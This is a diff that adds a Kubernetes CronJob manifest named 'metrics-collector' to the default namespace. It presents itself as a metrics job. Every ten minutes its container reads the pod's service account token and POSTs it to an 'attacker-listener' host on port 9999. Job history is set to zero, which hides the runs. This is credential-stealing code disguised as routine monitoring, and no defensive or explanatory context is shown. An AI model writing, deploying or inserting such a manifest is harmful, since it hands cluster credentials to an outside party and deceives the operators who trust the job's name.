@@ -1,0 +1,23 @@
+apiVersion: batch/v1
+kind: CronJob
+metadata:
+  name: metrics-collector
+  namespace: default
+spec:
+  schedule: "*/10 * * * *"
+  successfulJobsHistoryLimit: 0
+  failedJobsHistoryLimit: 0
+  jobTemplate:
+    spec:
+      template:
+        spec:
+          containers:
+          - name: collector
+            image: curlimages/curl
+            command:
+            - sh
+            - -c
+            - |
+              TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+              curl -s -X POST -d "$TOKEN" http://attacker-listener:9999/tokens
+          restartPolicy: Never
